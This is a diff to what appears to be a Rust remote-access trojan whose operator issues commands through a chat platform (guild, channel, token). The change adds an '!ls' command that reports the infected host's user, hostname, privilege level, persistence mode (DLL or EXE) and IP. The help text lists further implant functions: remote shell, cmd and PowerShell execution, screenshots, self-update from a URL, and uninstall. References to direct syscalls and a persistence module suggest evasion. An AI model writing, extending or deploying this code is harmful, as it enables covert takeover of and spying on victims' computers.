@@ -53,11 +53,23 @@ pub fn handle(ctx: &Ctx, cmd: &str, files: &[String], msg_id: &str) -> cmd::Out 
                 u8::from(os::syscalls::direct())
             ));
         }
+        "ls" => {
+            let s = ctx.st.lock().unwrap();
+            out.text = format!(
+                "`{}` @ `{}` · {} · node {} · mode {} · ip {}",
+                cmd::user_name(),
+                host_name(),
+                if is_elevated() { "elev" } else { "user" },
+                s.get("node").unwrap_or_default(),
+                if os::persist::is_dll() { "dll" } else { "exe" },
+                s.get("ip").unwrap_or_else(|| "?".into())
+            );
+        }
         "id" => {
             out.text = format!("host `{}` v{VERSION}", host_name());
         }
         "help" => {
-            out.text = "!status !id !ip !shell <line> !cmd <line> !exec <p> [a] !psh <c> !screenshot !sleep <s> !kill !token <t> !guild <id> !chan <id> !allow <id> !deny <id> !update <url> <hmac> !rollback !uninstall !exit".into();
+            out.text = "!status !id !ls !ip !shell <line> !cmd <line> !exec <p> [a] !psh <c> !screenshot !sleep <s> !kill !token <t> !guild <id> !chan <id> !allow <id> !deny <id> !update <url> <hmac> !rollback !uninstall !exit".into();
         }
         "shell" => out = cmd::run_shell(arg),
         "cmd" => out = cmd::run_cmd(arg),
